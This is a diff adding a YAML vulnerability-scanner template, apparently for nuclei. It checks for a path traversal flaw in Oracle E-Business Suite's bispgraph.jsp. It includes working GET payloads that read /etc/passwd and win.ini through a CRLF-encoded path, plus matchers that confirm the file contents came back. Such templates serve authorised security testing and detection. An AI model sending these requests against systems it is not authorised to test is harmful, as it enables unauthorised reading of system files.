@@ -1,0 +1,44 @@
+id: jaeles-oracle-ebs-lfi
+name: Oracle EBS bispgrapgh Path Traversal
+severity: high
+tags:
+- common
+- lfi
+- traversal
+- jaeles
+references:
+- https://www.blackhat.com/docs/us-16/materials/us-16-Litchfield-Hackproofing-Oracle-eBusiness-Suite-wp-4.pdf
+- https://www.blackhat.com/docs/us-16/materials/us-16-Litchfield-Hackproofing-Oracle-eBusiness-Suite.pdf
+- http://www.davidlitchfield.com/AssessingOraclee-BusinessSuite11i.pdf
+info:
+  imported-from: jaeles
+  confidence: certain
+requests:
+- method: GET
+  path:
+  - /OA_HTML/bispgraph.jsp%0D%0A.js?ifn=passwd&ifl=/etc/
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    words:
+    - 'root:'
+  - type: word
+    words:
+    - bin/bash
+- method: GET
+  path:
+  - /OA_HTML/bispgraph.jsp%0D%0A.js?ifn=win.ini&ifl=c:/windows/
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - ((status_code == 200) && ((contains(header, "[extensions]") || contains(body, "[extensions]")) || (contains(header, "[fonts]") || contains(body, "[fonts]"))))
